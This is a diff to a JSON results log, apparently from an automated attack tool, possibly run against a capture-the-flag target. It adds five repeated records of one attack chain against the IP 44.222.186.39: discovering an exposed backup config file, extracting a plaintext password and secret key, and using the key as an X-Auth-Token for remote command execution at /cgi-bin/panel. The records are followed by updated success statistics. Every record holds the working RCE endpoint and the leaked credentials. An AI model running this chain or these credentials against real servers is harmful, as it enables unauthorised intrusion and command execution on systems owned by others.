@@ -971,35 +971,300 @@
       "target_fingerprint": {},
       "findings_count": 21,
       "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775101661.354847,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/",
+        "Backup: /.backup/config.php.bak",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /robots.txt",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /cgi-bin/status",
+        "Endpoint: /.backup/",
+        "Endpoint: /admin",
+        "Endpoint: /flag.txt",
+        "Endpoint: /.htaccess",
+        "Endpoint: /",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /admin/",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /cgi-bin/auth"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {
+        "action_param": "action",
+        "token_param": "token",
+        "token_header": "X-Auth-Token"
+      },
+      "headers_required": [
+        "X-Auth-Token"
+      ],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 20,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775101669.957739,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/config.php.bak",
+        "Backup: /.backup/",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /.htpasswd",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /robots.txt",
+        "Endpoint: /",
+        "Endpoint: /admin",
+        "Endpoint: /admin/",
+        "Endpoint: /cgi-bin/auth",
+        "Endpoint: /.backup/",
+        "Endpoint: /flag.txt",
+        "Endpoint: /.htaccess",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /cgi-bin/status"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {
+        "action_param": "action",
+        "token_param": "token",
+        "token_header": "X-Auth-Token"
+      },
+      "headers_required": [
+        "X-Auth-Token"
+      ],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 20,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775101678.7683358,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/config.php.bak",
+        "Backup: /.backup/",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /.backup/",
+        "Endpoint: /flag.txt",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /robots.txt",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /admin",
+        "Endpoint: /admin/",
+        "Endpoint: /.htaccess",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /cgi-bin/auth",
+        "Endpoint: /cgi-bin/status"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {
+        "action_param": "action",
+        "token_param": "token",
+        "token_header": "X-Auth-Token"
+      },
+      "headers_required": [
+        "X-Auth-Token"
+      ],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 20,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775101687.52027,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/",
+        "Backup: /.backup/config.php.bak",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /robots.txt",
+        "Endpoint: /.backup/",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /.htaccess",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /admin",
+        "Endpoint: /",
+        "Endpoint: /admin/",
+        "Endpoint: /cgi-bin/status",
+        "Endpoint: /cgi-bin/auth",
+        "Endpoint: /flag.txt"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {
+        "action_param": "action",
+        "token_param": "token",
+        "token_header": "X-Auth-Token"
+      },
+      "headers_required": [
+        "X-Auth-Token"
+      ],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 20,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775101696.085658,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/",
+        "Backup: /.backup/config.php.bak",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /",
+        "Endpoint: /robots.txt",
+        "Endpoint: /cgi-bin/status",
+        "Endpoint: /admin",
+        "Endpoint: /admin/",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /.backup/",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /flag.txt",
+        "Endpoint: /cgi-bin/auth",
+        "Endpoint: /.htaccess",
+        "Endpoint: /.htpasswd"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {
+        "action_param": "action",
+        "token_param": "token",
+        "token_header": "X-Auth-Token"
+      },
+      "headers_required": [
+        "X-Auth-Token"
+      ],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 20,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
     }
   ],
   "strategies": {
     "best_action_params": [
       [
         "action",
-        11
+        16
       ]
     ],
     "best_token_params": [
       [
         "token",
-        11
+        16
       ]
     ],
     "common_bypasses": [],
     "successful_chains": [
       [
         "Backup file discovery -> Backup: /.backup/config.php.bak -> Backup: /.backup/ -> Extracted secret -> Extracted secret",
-        13
+        15
       ],
       [
         "Backup file discovery -> Backup: /.backup/ -> Backup: /.backup/config.php.bak -> Extracted secret -> Extracted secret",
-        6
+        9
       ]
     ],
-    "avg_capture_time": 12.58578947368421,
-    "total_captures": 19,
+    "avg_capture_time": 9.96375,
+    "total_captures": 24,
     "fastest_capture": 0
   },
-  "updated": 1775100097.352535
+  "updated": 1775101696.08572
 }
